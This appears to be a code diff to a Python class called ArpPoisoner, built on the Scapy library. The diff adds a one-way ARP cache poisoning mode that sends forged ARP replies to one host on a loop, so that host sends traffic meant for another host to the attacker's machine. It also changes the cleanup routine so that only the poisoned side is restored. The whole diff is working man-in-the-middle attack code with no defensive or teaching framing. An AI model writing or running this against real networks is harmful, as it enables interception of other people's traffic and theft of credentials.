@@ -12,6 +12,7 @@ class ArpPoisoner:
         self.server_mac = None
         self._stop_event = Event()
         self._thread = None
+        self._one_way = False
 
     def discover_targets(self):
         found = []
@@ -45,6 +46,7 @@ class ArpPoisoner:
         return None
 
     def start(self, interval=5):
+        self._one_way = False
         client_reply = Ether(dst=self.client_mac) / ARP(
             op=2, psrc=self.server_ip, hwsrc=self.self_mac, pdst=self.client_ip, hwdst=self.client_mac
         )
@@ -60,14 +62,44 @@ class ArpPoisoner:
         self._thread = Thread(target=loop, daemon=True)
         self._thread.start()
 
+    def start_one_way(self, poisoned_ip, recipient_ip, interval=5):
+        """Poison recipient_ip's ARP entry for poisoned_ip only."""
+        self._one_way = True
+        self.client_ip = poisoned_ip
+        self.server_ip = recipient_ip
+        self.client_mac = self._resolve_mac(poisoned_ip)
+        self.server_mac = self._resolve_mac(recipient_ip)
+        if not self.client_mac or not self.server_mac:
+            raise RuntimeError("Could not resolve one-way ARP poison targets.")
+
+        poison_reply = Ether(dst=self.server_mac) / ARP(
+            op=2,
+            psrc=self.client_ip,
+            hwsrc=self.self_mac,
+            pdst=self.server_ip,
+            hwdst=self.server_mac,
+        )
+
+        def loop():
+            while not self._stop_event.is_set():
+                sendp(poison_reply, iface=self.iface, verbose=0)
+                self._stop_event.wait(interval)
+
+        self._stop_event.clear()
+        self._thread = Thread(target=loop, daemon=True)
+        self._thread.start()
+
     def stop(self):
         self._stop_event.set()
         if self._thread:
             self._thread.join()
-        heal_client = Ether(dst=self.client_mac) / ARP(
-            op=2, psrc=self.server_ip, hwsrc=self.server_mac, pdst=self.client_ip, hwdst=self.client_mac
-        )
         heal_server = Ether(dst=self.server_mac) / ARP(
             op=2, psrc=self.client_ip, hwsrc=self.client_mac, pdst=self.server_ip, hwdst=self.server_mac
         )
-        sendp([heal_client, heal_server], iface=self.iface, count=3, verbose=0)
+        if self._one_way:
+            sendp(heal_server, iface=self.iface, count=3, verbose=0)
+        else:
+            heal_client = Ether(dst=self.client_mac) / ARP(
+                op=2, psrc=self.server_ip, hwsrc=self.server_mac, pdst=self.client_ip, hwdst=self.client_mac
+            )
+            sendp([heal_client, heal_server], iface=self.iface, count=3, verbose=0)
